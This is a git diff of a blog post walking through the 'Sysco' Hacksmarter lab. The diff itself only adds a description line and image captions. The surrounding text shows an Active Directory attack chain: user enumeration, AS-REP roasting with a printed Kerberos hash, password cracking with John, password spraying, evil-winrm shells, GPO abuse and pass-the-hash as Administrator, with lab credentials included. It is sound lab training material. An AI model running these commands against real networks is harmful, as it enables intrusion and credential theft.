@@ -1,5 +1,6 @@
 ---
 title: Sysco Walkthrough - Hacksmarter
+description: "Sysco Hacksmarter walkthrough: AS-REP roasting, Roundcube, evil-winrm and GPO abuse with pygpoabuse to dump the administrator NTLM hash."
 date: 2026-12-08 00:00:00 +0000
 categories: [Active Directory]
 tags: [Windows, Privilege Escalation, DLL hijacking, Bloodhound]
@@ -195,39 +196,39 @@ OS and Service detection performed. Please report any incorrect results at https
 
 #### Generate Hosts file
 
-![alt text](image.png)
+![Generate Hosts file - Sysco walkthrough, screenshot 1](image.png){: width="945" height="97" }
 
-![alt text](image-1.png)
+![Generate Hosts file - Sysco walkthrough, screenshot 2](image-1.png){: width="949" height="529" }
 
 Didn’t find anything
 
-![alt text](image-2.png)
+![Generate Hosts file - Sysco walkthrough, screenshot 3](image-2.png){: width="949" height="529" }
 
 ### HTTP Enumeration
 
 Homepage
 
-![alt text](image-3.png)
+![HTTP Enumeration - Sysco walkthrough, screenshot 4](image-3.png){: width="949" height="529" }
 
 Let’s find user and any other information we can use of.
 
-![alt text](image-4.png)
+![HTTP Enumeration - Sysco walkthrough, screenshot 5](image-4.png){: width="1920" height="849" }
 
 Now we generate wordlist from this info.
 
-![alt text](image-5.png)
+![HTTP Enumeration - Sysco walkthrough, screenshot 6](image-5.png){: width="957" height="517" }
 
 Let’s use Kerbrute to find valid users. Found 3 Users.
 
-![alt text](image-6.png)
+![HTTP Enumeration - Sysco walkthrough, screenshot 7](image-6.png){: width="957" height="517" }
 
-![alt text](image-7.png)
+![HTTP Enumeration - Sysco walkthrough, screenshot 8](image-7.png){: width="957" height="517" }
 
 ## Let’s Try AS-Rep Roasting
 
 And here after running we got the password for Jack Dowland.
 
-![alt text](image-8.png)
+![Let’s Try AS-Rep Roasting - Sysco walkthrough, screenshot 9](image-8.png){: width="940" height="274" }
 
 ### Let’s crack it via John
 
@@ -237,7 +238,7 @@ Save this hash in hash.txt.
 echo '$krb5asrep$23$Jack.Dowland@SYSCO.LOCAL:ed8b30b4fd176e422447629b42c065c2$68b7f7e5e736565dcfacb72093a17c893c9ee6adb9fda4b00001c67b4693ad8772673188085e236089e630f16aa0668b9e1b33d4d309885f00ed637f9693c717c1e0ef4fb3eccfa3880e36a3248ecabc3fe63ac55d315a238b7b99d76d2276b16d261d359b95678007e799aaff58e1487fe138500810ab7221c97308c34bd5c18605d59b83e22276b6c87863398d366e53deeb0d413d6c1ff903ece153add5458c2062519a3ec67a9b1c84ce2b5b78ac59998a4eff8f5c9d54ffa07c58d8344fb32e5b09a82390729ea9e1f9fede8fff99049cb743e3b6a5d3cf842f1ed6e782e4ad9e9c871e5a78d064' > hash.txt
 ```
 
-![alt text](image-9.png)
+![Let’s crack it via John - Sysco walkthrough, screenshot 10](image-9.png){: width="952" height="407" }
 
 After running this we got Jack Dowland password. 
 
@@ -245,7 +246,7 @@ After running this we got Jack Dowland password.
 john hash.txt -w=/usr/share/wordlists/rockyou.txt
 ```
 
-![alt text](image-10.png)
+![Let’s crack it via John - Sysco walkthrough, screenshot 11](image-10.png){: width="958" height="230" }
 
 ## Checking the access of the user and pass on multiple services enabled.
 
@@ -255,7 +256,7 @@ RDP - Confirmed (No Gui)
 Winrm - Invalid
 ```
 
-![alt text](image-11.png)
+![Checking the access of the user and pass on multiple services enabled - Sysco walkthrough, screenshot 12](image-11.png){: width="962" height="230" }
 
 ## Bloodhound Exfilteration
 
@@ -263,23 +264,23 @@ Winrm - Invalid
 bloodhound-python -u 'Jack.Dowland' -p 'musicman1' -d 'sysco.local' -ns 10.1.116.103 -c ALL --zip --dns-tcp
 ```
 
-![alt text](image-12.png)
+![Bloodhound Exfilteration - Sysco walkthrough, screenshot 13](image-12.png){: width="959" height="420" }
 
 Feroxbuster output gives us Roundcube.
 
-![alt text](image-13.png)
+![Bloodhound Exfilteration - Sysco walkthrough, screenshot 14](image-13.png){: width="903" height="392" }
 
-![alt text](image-14.png)
+![Bloodhound Exfilteration - Sysco walkthrough, screenshot 15](image-14.png){: width="951" height="386" }
 
-![alt text](image-15.png)
+![Bloodhound Exfilteration - Sysco walkthrough, screenshot 16](image-15.png){: width="1920" height="582" }
 
 Logged in as Jack
 
-![alt text](image-16.png)
+![Bloodhound Exfilteration - Sysco walkthrough, screenshot 17](image-16.png){: width="1917" height="627" }
 
-![alt text](image-17.png)
+![Bloodhound Exfilteration - Sysco walkthrough, screenshot 18](image-17.png){: width="1920" height="619" }
 
-![alt text](image-18.png)
+![Bloodhound Exfilteration - Sysco walkthrough, screenshot 19](image-18.png){: width="1730" height="727" }
 
 ### Cracking the hash
 
@@ -288,19 +289,19 @@ cat hash1.txt
 john hash1.txt -w=/usr/share/wordlists/rockyou.txt
 ```
 
-![alt text](image-19.png)
+![Cracking the hash - Sysco walkthrough, screenshot 20](image-19.png){: width="577" height="79" }
 
-![alt text](image-20.png)
+![Cracking the hash - Sysco walkthrough, screenshot 21](image-20.png){: width="948" height="245" }
 
 ```bash
 nxc smb 10.1.116.103 -u users.txt -p "Chocolate1"
 ```
 
-![alt text](image-21.png)
+![Cracking the hash - Sysco walkthrough, screenshot 22](image-21.png){: width="959" height="273" }
 
 Key Finding Lainey is in the Remote Managements Groups, meaning we can access winrm using lainey credentials.
 
-![alt text](image-22.png)
+![Cracking the hash - Sysco walkthrough, screenshot 23](image-22.png){: width="1224" height="670" }
 
 ## Shell as lainey
 
@@ -308,59 +309,59 @@ Key Finding Lainey is in the Remote Managements Groups, meaning we can access wi
 nxc winrm 10.1.116.103 -u lainey.moore -p "Chocolate1"
 ```
 
-![alt text](image-23.png)
+![Shell as lainey - Sysco walkthrough, screenshot 24](image-23.png){: width="959" height="112" }
 
 ```bash
 evil-winrm -i 10.1.116.103 -u lainey.moore -p "Chocolate1"
 ```
 
-![alt text](image-24.png)
+![Shell as lainey - Sysco walkthrough, screenshot 25](image-24.png){: width="957" height="464" }
 
-![alt text](image-25.png)
+![Shell as lainey - Sysco walkthrough, screenshot 26](image-25.png){: width="717" height="308" }
 
 # Privilege Escalation to Administrator
 
-![alt text](image-26.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 27](image-26.png){: width="958" height="672" }
 
-![alt text](image-27.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 28](image-27.png){: width="957" height="281" }
 
 ```bash
 nxc winrm 10.1.116.103 -u users.txt -p '5y5coSmarter2025!!!'
 ```
 
-![alt text](image-28.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 29](image-28.png){: width="941" height="228" }
 
 ```bash
 evil-winrm -i 10.1.116.103 -u greg.shields -p '5y5coSmarter2025!!!'
 ```
 
-![alt text](image-29.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 30](image-29.png){: width="963" height="309" }
 
 Now we can see the GPO exploitation path clearly
 
-![alt text](image-30.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 31](image-30.png){: width="1631" height="742" }
 
 We will use pyGPOAbuse.
 
-![alt text](image-31.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 32](image-31.png){: width="957" height="337" }
 
-![alt text](image-32.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 33](image-32.png){: width="916" height="877" }
 
 john:H4x00r123
 
 After waiting for some time, we got the user reflected in the domain, lets try to login
 
-![alt text](image-33.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 34](image-33.png){: width="786" height="236" }
 
-![alt text](image-34.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 35](image-34.png){: width="951" height="324" }
 
-![alt text](image-35.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 36](image-35.png){: width="835" height="139" }
 
 ```bash
 nxc smb 10.1.116.103 -u Administrator -H '50cebf01ad04b46ba1b26d867537f56f'
 evil-winrm -i 10.1.116.103 -u Administrator -H '50cebf01ad04b46ba1b26d867537f56f'
 ```
 
-![alt text](image-36.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 37](image-36.png){: width="951" height="409" }
 
-![alt text](image-37.png)
+![Privilege Escalation to Administrator - Sysco walkthrough, screenshot 38](image-37.png){: width="814" height="317" }
